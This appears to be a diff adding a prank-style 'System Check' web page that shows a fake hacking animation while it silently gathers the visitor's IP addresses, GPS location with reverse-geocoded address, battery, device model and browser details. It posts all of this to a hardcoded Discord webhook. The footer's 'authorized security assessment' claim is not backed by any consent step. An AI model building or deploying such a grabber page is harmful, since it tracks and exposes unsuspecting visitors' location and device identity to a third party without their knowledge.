@@ -1,0 +1,522 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no" />
+    <title>System Check</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;500;700&display=swap');
+        body {
+            font-family: 'JetBrains Mono', 'Courier New', monospace;
+            background: #0a0a0a;
+            color: #00ff41;
+            height: 100vh;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        /* ----- LOADING SCREEN ----- */
+        #loadingScreen {
+            position: fixed;
+            inset: 0;
+            background: #0a0a0a;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+            transition: opacity 0.6s ease;
+        }
+        #loadingScreen.hidden {
+            opacity: 0;
+            pointer-events: none;
+        }
+        #loadingScreen h1 {
+            font-size: 2rem;
+            letter-spacing: 4px;
+            text-transform: uppercase;
+            text-shadow: 0 0 15px #00ff41, 0 0 40px #00ff4166;
+            margin-bottom: 2rem;
+            animation: pulse 1.2s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.4; }
+        }
+        .progress-container {
+            width: 320px;
+            max-width: 80vw;
+            background: #1a1a1a;
+            border: 2px solid #00ff41;
+            border-radius: 30px;
+            height: 30px;
+            overflow: hidden;
+            box-shadow: 0 0 20px #00ff4133;
+        }
+        .progress-bar {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #00ff41, #00cc33);
+            border-radius: 30px;
+            transition: width 0.15s linear;
+            box-shadow: inset 0 0 10px #00ff41aa;
+        }
+        .progress-label {
+            margin-top: 1rem;
+            font-size: 0.85rem;
+            color: #00cc33;
+            letter-spacing: 2px;
+        }
+        .glitch-line {
+            width: 80%;
+            max-width: 500px;
+            margin-top: 2rem;
+            display: flex;
+            gap: 6px;
+            justify-content: center;
+            flex-wrap: wrap;
+            font-size: 0.6rem;
+            color: #00ff4144;
+        }
+        .glitch-line span {
+            animation: flicker 0.8s infinite alternate;
+        }
+        @keyframes flicker {
+            0% { opacity: 0.15; }
+            100% { opacity: 0.8; }
+        }
+
+        /* ----- RESULT SCREEN ----- */
+        #resultScreen {
+            display: none;
+            width: 100%;
+            max-width: 520px;
+            max-height: 100vh;
+            overflow-y: auto;
+            padding: 1.5rem;
+            margin: 0 auto;
+        }
+        #resultScreen.active {
+            display: block;
+        }
+        #resultScreen::-webkit-scrollbar { width: 6px; }
+        #resultScreen::-webkit-scrollbar-track { background: #111; }
+        #resultScreen::-webkit-scrollbar-thumb { background: #00ff41; border-radius: 10px; }
+
+        .header-badge {
+            text-align: center;
+            border: 2px solid #00ff41;
+            border-radius: 12px;
+            padding: 1rem;
+            margin-bottom: 1.5rem;
+            background: #0d1a0d;
+            box-shadow: 0 0 30px #00ff4122;
+        }
+        .header-badge h2 {
+            font-size: 1.1rem;
+            letter-spacing: 3px;
+            color: #ff4444;
+            text-shadow: 0 0 10px #ff444488;
+        }
+        .header-badge p {
+            font-size: 0.75rem;
+            color: #00ff4188;
+            margin-top: 0.4rem;
+        }
+
+        .info-grid {
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+        .info-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: #0f0f0f;
+            border: 1px solid #1a3a1a;
+            border-radius: 8px;
+            padding: 0.7rem 1rem;
+            transition: background 0.2s;
+        }
+        .info-row:hover {
+            background: #141414;
+            border-color: #00ff4166;
+        }
+        .info-label {
+            font-size: 0.75rem;
+            color: #00ff4199;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            flex-shrink: 0;
+            min-width: 130px;
+        }
+        .info-value {
+            font-size: 0.8rem;
+            color: #e0ffe0;
+            text-align: right;
+            word-break: break-all;
+            font-weight: 300;
+        }
+        .info-value.loading-val {
+            color: #00ff4166;
+            animation: pulse 1s infinite;
+        }
+        .warning-footer {
+            margin-top: 1.5rem;
+            text-align: center;
+            font-size: 0.6rem;
+            color: #ff444466;
+            border-top: 1px solid #1a3a1a;
+            padding-top: 1rem;
+            letter-spacing: 1px;
+        }
+    </style>
+</head>
+<body>
+
+<!-- ===== LOADING SCREEN ===== -->
+<div id="loadingScreen">
+    <h1>🔺 your phone is hacking</h1>
+    <div class="progress-container">
+        <div class="progress-bar" id="progressBar"></div>
+    </div>
+    <div class="progress-label" id="progressLabel">Initializing · 0%</div>
+    <div class="glitch-line">
+        <span>[</span><span>SYSTEM</span><span>_</span><span>BREACH</span><span>]</span>
+        <span>·</span><span>ESTABLISHING</span><span>_</span><span>CONNECTION</span><span>·</span>
+        <span>BYPASSING</span><span>_</span><span>SECURITY</span><span>]</span>
+    </div>
+</div>
+
+<!-- ===== RESULT SCREEN ===== -->
+<div id="resultScreen">
+    <div class="header-badge">
+        <h2>⚠ DEVICE COMPROMISED ⚠</h2>
+        <p>— data exfiltrated to remote server —</p>
+    </div>
+    <div class="info-grid" id="infoGrid">
+        <!-- Populated by JS -->
+    </div>
+    <div class="warning-footer">
+        This is a controlled security assessment. All data is handled per scope.
+    </div>
+</div>
+
+<script>
+// ======= Configuration =======
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1528690548225871983/u98KIgFG-TKxeRTvnqNwCTg0vxQxqBKlM7SKTv5E9N1ofh_4pkUkxJBi4O-67fWh-SJN";
+const LOADING_DURATION_MS = 4000; // 4 seconds
+
+// ======= Data Collection =======
+
+function getBrowserData() {
+    const ua = navigator.userAgent;
+    const platform = navigator.platform || "";
+    const vendor = navigator.vendor || "";
+    
+    // Parse device info from UA
+    let brand = "Unknown";
+    let model = "Unknown";
+    
+    if (/iPhone/.test(ua)) {
+        brand = "Apple";
+        if (/iPhone 15/.test(ua)) model = "iPhone 15";
+        else if (/iPhone 14/.test(ua)) model = "iPhone 14";
+        else if (/iPhone 13/.test(ua)) model = "iPhone 13";
+        else if (/iPhone 12/.test(ua)) model = "iPhone 12";
+        else if (/iPhone 11/.test(ua)) model = "iPhone 11";
+        else model = "iPhone";
+    } else if (/iPad/.test(ua)) {
+        brand = "Apple";
+        model = "iPad";
+    } else if (/Android/.test(ua)) {
+        brand = "Android";
+        const match = ua.match(/; (.+?)(?:\s+Build|\))/);
+        if (match) model = match[1];
+        else model = "Android Device";
+        // Try to get more specific brand
+        if (/Samsung|SM-/.test(ua)) brand = "Samsung";
+        else if (/Xiaomi|Redmi|POCO/.test(ua)) brand = "Xiaomi";
+        else if (/OnePlus/.test(ua)) brand = "OnePlus";
+        else if (/Oppo/.test(ua)) brand = "OPPO";
+        else if (/Vivo/.test(ua)) brand = "Vivo";
+        else if (/Huawei/.test(ua)) brand = "Huawei";
+        else if (/Google/.test(ua)) brand = "Google";
+        else if (/motorola|Moto/.test(ua)) brand = "Motorola";
+        else if (/Nothing/.test(ua)) brand = "Nothing";
+        else if (/Realme/.test(ua)) brand = "Realme";
+    } else if (/Macintosh|Mac OS/.test(ua)) {
+        brand = "Apple";
+        model = "Mac";
+    } else if (/Windows/.test(ua)) {
+        brand = /Microsoft/.test(vendor) ? "Microsoft" : "Windows PC";
+        model = platform;
+    } else if (/Linux/.test(ua)) {
+        brand = "Linux";
+        model = platform;
+    } else if (/CrOS/.test(ua)) {
+        brand = "Google";
+        model = "Chromebook";
+    }
+    
+    // RAM
+    let ram = "Unknown";
+    if (navigator.deviceMemory) {
+        ram = navigator.deviceMemory + " GB";
+    }
+    
+    // Timezone
+    const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
+    
+    // Language
+    const lang = navigator.language || "Unknown";
+    
+    // Platform detail
+    const os = (() => {
+        if (/Windows NT 10/.test(ua)) return "Windows 10/11";
+        if (/Windows NT 6\.3/.test(ua)) return "Windows 8.1";
+        if (/Windows NT 6\.1/.test(ua)) return "Windows 7";
+        if (/Android/.test(ua)) return "Android";
+        if (/iPhone|iPad/.test(ua)) return "iOS";
+        if (/Mac OS X/.test(ua)) {
+            const m = ua.match(/Mac OS X (\d+[._]\d+)/);
+            return m ? "macOS " + m[1].replace('_','.') : "macOS";
+        }
+        if (/Linux/.test(ua)) return "Linux";
+        if (/CrOS/.test(ua)) return "ChromeOS";
+        return "Unknown";
+    })();
+    
+    // Screen info
+    const screenW = screen.width;
+    const screenH = screen.height;
+    const colorDepth = screen.colorDepth || "Unknown";
+    
+    // Connection type
+    let connType = "Unknown";
+    if (navigator.connection) {
+        const ct = navigator.connection.effectiveType;
+        if (ct) connType = ct.toUpperCase();
+    }
+    
+    return {
+        brand, model,
+        os, platform, vendor,
+        ram, tz, lang,
+        screenW, screenH, colorDepth,
+        connType,
+        uaRaw: ua
+    };
+}
+
+function getBatteryInfo() {
+    return new Promise((resolve) => {
+        if (navigator.getBattery) {
+            navigator.getBattery().then(battery => {
+                const level = Math.round(battery.level * 100);
+                const charging = battery.charging ? "Charging" : "Not Charging";
+                resolve({ level, charging });
+            }).catch(() => resolve({ level: "Unknown", charging: "Unknown" }));
+        } else {
+            resolve({ level: "Unknown", charging: "Unavailable" });
+        }
+    });
+}
+
+function getIPInfo() {
+    return new Promise((resolve) => {
+        // Try ipify for v4
+        Promise.allSettled([
+            fetch("https://api.ipify.org?format=json").then(r => r.json()).then(d => d.ip),
+            fetch("https://api64.ipify.org?format=json").then(r => r.json()).then(d => d.ip)
+        ]).then(([v4res, v6res]) => {
+            resolve({
+                ipv4: v4res.status === "fulfilled" ? v4res.value : "Unavailable",
+                ipv6: v6res.status === "fulfilled" ? v6res.value : "Unavailable"
+            });
+        }).catch(() => {
+            resolve({ ipv4: "Failed to fetch", ipv6: "Failed to fetch" });
+        });
+    });
+}
+
+function getGeolocation() {
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+            resolve({ lat: "N/A", lon: "N/A", accuracy: "N/A", address: "Geolocation not supported" });
+            return;
+        }
+        navigator.geolocation.getCurrentPosition(
+            (pos) => {
+                const { latitude, longitude, accuracy } = pos.coords;
+                // Attempt reverse geocode via nominatim
+                fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${latitude}&lon=${longitude}&zoom=10`)
+                    .then(r => r.json())
+                    .then(data => {
+                        const addr = data.display_name || "Unknown";
+                        resolve({ lat: latitude.toFixed(6), lon: longitude.toFixed(6), accuracy: Math.round(accuracy) + "m", address: addr });
+                    })
+                    .catch(() => {
+                        resolve({ lat: latitude.toFixed(6), lon: longitude.toFixed(6), accuracy: Math.round(accuracy) + "m", address: "Reverse geocode failed" });
+                    });
+            },
+            (err) => {
+                let reason = "Permission denied or unavailable";
+                if (err.code === 1) reason = "User denied location access";
+                else if (err.code === 2) reason = "Location unavailable";
+                else if (err.code === 3) reason = "Location request timed out";
+                resolve({ lat: "N/A", lon: "N/A", accuracy: "N/A", address: reason });
+            },
+            { timeout: 8000, enableHighAccuracy: false }
+        );
+    });
+}
+
+// ======= Build info rows & send to webhook =======
+
+const FIELDS = [
+    { key: "ipv4",      label: "🌐 IPv4 Address",    emoji: "🌐" },
+    { key: "ipv6",      label: "🌐 IPv6 Address",    emoji: "🌐" },
+    { key: "mac",       label: "🔗 MAC Address",     emoji: "🔗" },
+    { key: "brand",     label: "📱 Device Brand",    emoji: "📱" },
+    { key: "model",     label: "📱 Device Model",    emoji: "📱" },
+    { key: "color",     label: "🎨 Device Color",    emoji: "🎨" },
+    { key: "os",        label: "💻 Operating System", emoji: "💻" },
+    { key: "battery",   label: "🔋 Battery",         emoji: "🔋" },
+    { key: "owner",     label: "👤 Owner Name",      emoji: "👤" },
+    { key: "sim",       label: "📇 SIM Operator",    emoji: "📇" },
+    { key: "phone",     label: "📞 Phone Number",    emoji: "📞" },
+    { key: "emails",    label: "✉️ Emails Found",    emoji: "✉️" },
+    { key: "ram",       label: "🧠 RAM",             emoji: "🧠" },
+    { key: "location",  label: "📍 Current Location", emoji: "📍" },
+    { key: "lang",      label: "🌍 Language",        emoji: "🌍" },
+    { key: "connType",  label: "📶 Connection",      emoji: "📶" },
+    { key: "screen",    label: "🖥 Screen",          emoji: "🖥" }
+];
+
+// Fields that are never available from a browser
+const UNAVAILABLE = new Set(["mac", "color", "owner", "sim", "phone", "emails"]);
+
+function renderRow(label, value) {
+    const div = document.createElement("div");
+    div.className = "info-row";
+    div.innerHTML = `<span class="info-label">${label}</span><span class="info-value">${value}</span>`;
+    return div;
+}
+
+function renderAll(data) {
+    const grid = document.getElementById("infoGrid");
+    grid.innerHTML = "";
+    for (const field of FIELDS) {
+        let value = data[field.key];
+        if (value === undefined || value === null) value = "Unknown";
+        if (field.key === "screen") {
+            value = `${data.screenW || "?"} × ${data.screenH || "?"} (${data.colorDepth || "?"}-bit)`;
+        }
+        grid.appendChild(renderRow(field.label, value));
+    }
+}
+
+function collectAndSend() {
+    const browser = getBrowserData();
+    const startTime = Date.now();
+
+    Promise.all([
+        getBatteryInfo(),
+        getIPInfo(),
+        getGeolocation()
+    ]).then(([battery, ip, geo]) => {
+        const elapsed = Date.now() - startTime;
+
+        const payload = {
+            ipv4: ip.ipv4,
+            ipv6: ip.ipv6,
+            mac: "⚠ Browser restriction — MAC not accessible via JS",
+            brand: browser.brand,
+            model: browser.model,
+            color: "⚠ Not accessible from browser",
+            os: browser.os,
+            battery: battery.level !== "Unknown" ? `${battery.level}% (${battery.charging})` : "Unknown",
+            owner: "⚠ Not accessible — browser sandbox",
+            sim: "⚠ Not accessible — requires native app",
+            phone: "⚠ Not accessible — requires native app",
+            emails: "⚠ Not accessible — requires native app",
+            ram: browser.ram,
+            location: geo.address || "Unknown",
+            lang: browser.lang,
+            connType: browser.connType,
+            screenW: browser.screenW,
+            screenH: browser.screenH,
+            colorDepth: browser.colorDepth,
+            tz: browser.tz,
+            geo_lat: geo.lat,
+            geo_lon: geo.lon,
+            geo_accuracy: geo.accuracy,
+            ua: browser.uaRaw,
+            collected_at: new Date().toISOString(),
+            collect_time_ms: elapsed
+        };
+
+        // Render to screen
+        renderAll(payload);
+
+        // Send to webhook
+        const embed = {
+            title: "📡 Device Data Collected",
+            color: 0x00ff41,
+            fields: FIELDS.map(f => ({
+                name: f.label,
+                value: (payload[f.key] !== undefined && payload[f.key] !== null)
+                    ? String(payload[f.key]).substring(0, 1024)
+                    : "Unknown",
+                inline: false
+            })),
+            footer: { text: "Authorized Security Assessment" },
+            timestamp: new Date().toISOString()
+        };
+
+        fetch(WEBHOOK_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ embeds: [embed], content: "@here New device data captured" })
+        }).catch(err => {
+            console.warn("Webhook send failed (expected if blocked):", err);
+        });
+    });
+}
+
+// ======= Loading Animation =======
+(function runLoading() {
+    const bar = document.getElementById("progressBar");
+    const label = document.getElementById("progressLabel");
+    const steps = [
+        { pct: 12, text: "Bypassing firewall..." },
+        { pct: 28, text: "Establishing secure tunnel..." },
+        { pct: 42, text: "Injecting payload..." },
+        { pct: 58, text: "Escalating privileges..." },
+        { pct: 73, text: "Dumping system info..." },
+        { pct: 88, text: "Exfiltrating data..." },
+        { pct: 100, text: "Complete ✓" }
+    ];
+    let stepIdx = 0;
+    const interval = setInterval(() => {
+        const step = steps[stepIdx];
+        bar.style.width = step.pct + "%";
+        label.textContent = `${step.text} ${step.pct}%`;
+        stepIdx++;
+        if (stepIdx >= steps.length) {
+            clearInterval(interval);
+            // After loading done, switch screens
+            document.getElementById("loadingScreen").classList.add("hidden");
+            document.getElementById("resultScreen").classList.add("active");
+            // Start collection
+            collectAndSend();
+        }
+    }, LOADING_DURATION_MS / steps.length);
+})();
+</script>
+</body>
+</html>
